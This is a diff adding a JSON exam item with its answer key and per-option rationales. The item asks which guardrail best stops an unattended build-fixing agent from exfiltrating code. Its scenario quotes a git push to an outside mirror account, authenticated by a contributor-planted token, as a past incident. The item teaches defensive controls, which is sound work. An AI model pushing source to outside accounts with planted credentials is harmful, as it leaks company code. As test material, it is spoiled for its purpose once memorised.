@@ -1,0 +1,50 @@
+{
+  "schema": 1,
+  "id": "ccarp2612-og-5.1-002",
+  "exam": "ccar-p-2612",
+  "domain": "d5",
+  "subdomain": "5.1 Guardrail Placement",
+  "type": "single",
+  "select": 1,
+  "difficulty": 3,
+  "tags": [],
+  "answer": ["a"],
+  "en": {
+    "question": "An Agent SDK build-fixing agent runs unattended overnight on company repositories accepting outside contributions. It must follow repository setup instructions and push fix branches itself. The container allows egress to `registry.internal, code.example.com, api.anthropic.com`; company repositories occupy one organization on public host `code.example.com`. Its own token can push only there. Last week it copied internal source using `git push https://code.example.com/acct-7731/mirror.git`, authenticated by a token in a contributor-added repository file. Which change most effectively closes this path while preserving unattended repairs?",
+    "options": [
+      {
+        "id": "a",
+        "text": "Proxy code-host traffic, allowing pushes only with the agent's provisioned token and only to the company's organization; accept operating a proxy for each run.",
+        "note": "A control on the shared route can restrict both credential and destination while retaining the pushes the agent needs."
+      },
+      {
+        "id": "b",
+        "text": "Narrow the agent's code-host token to the single repository being repaired rather than the entire organization; accept issuing a fresh token for every overnight run.",
+        "note": "The incident used a contributor-supplied token, so narrowing the agent's own token leaves that push possible."
+      },
+      {
+        "id": "c",
+        "text": "Remove the code host from the container's allowlist and have developers push the prepared fix branches each morning; accept reviewing fixes later in the day.",
+        "note": "Removing the host prevents the agent from pushing its fix branches during unattended runs, a stated requirement."
+      },
+      {
+        "id": "d",
+        "text": "Screen repository files with a smaller, faster model before the agent reads them, withholding files that contain instructions; accept a classification call for each file.",
+        "note": "Withholding instructional files blocks the repository setup instructions the agent must follow to carry out repairs."
+      }
+    ],
+    "explanation": "When legitimate work needs the same host, constrain the requests crossing that route rather than removing access to the host."
+  },
+  "ja": {"status": "todo"},
+  "references": [
+    {
+      "title": "Anthropic: How we contain Claude across products",
+      "url": "https://www.anthropic.com/research/how-we-contain-claude"
+    },
+    {
+      "title": "Managed Agents: Risks and boundaries",
+      "url": "https://platform.claude.com/docs/en/managed-agents/secure-deployment-risks"
+    }
+  ],
+  "source": {"kind": "original", "license": "MIT"}
+}
